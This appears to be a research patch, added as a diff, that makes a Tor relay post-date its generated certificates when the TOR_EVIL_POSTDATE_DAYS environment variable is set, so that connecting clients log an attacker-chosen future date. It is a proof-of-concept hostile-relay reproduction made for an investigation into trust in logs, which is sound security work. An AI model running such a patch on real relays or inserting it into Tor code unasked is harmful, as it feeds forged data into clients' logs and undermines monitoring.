@@ -1,0 +1,35 @@
+Evil-relay reproduction patch for Tor 0.4.9.15.
+
+Single, environment-gated change to src/lib/tls/x509.c: when
+TOR_EVIL_POSTDATE_DAYS is set to a positive integer, every certificate Tor
+generates has its notBefore post-dated by that many days. This reuses Tor's
+real certificate-generation machinery (same key, same CERTS-cell path); only
+the lifetime window is shifted into the future. Unset = stock behaviour
+(control case). The patch exists ONLY to make a relay/bridge present an
+attacker-chosen future notBefore to a dialing client, so the client logs it.
+
+Apply from the Tor source root:  patch -p1 < evil-relay-postdate.patch
+
+--- a/src/lib/tls/x509.c
++++ b/src/lib/tls/x509.c
+@@ -50,6 +50,22 @@
+
+   *start_time_out = start_time;
+   *end_time_out = end_time;
++
++  /* EVIL-RELAY REPRO (Tor-log-trust investigation only).
++   * If TOR_EVIL_POSTDATE_DAYS>0, post-date EVERY generated cert's not-before
++   * by that many days. A dialing client then logs an attacker-chosen future
++   * "certificate lifetime runs from <future>" which a log parser reads. Unset =
++   * stock behaviour (control case). */
++  {
++    const char *evil_days_str = getenv("TOR_EVIL_POSTDATE_DAYS");
++    if (evil_days_str) {
++      long evil_days = atol(evil_days_str);
++      if (evil_days > 0) {
++        *start_time_out = now + (time_t)evil_days * 24 * 3600;
++        *end_time_out = *start_time_out + (time_t)cert_lifetime;
++      }
++    }
++  }
+ }
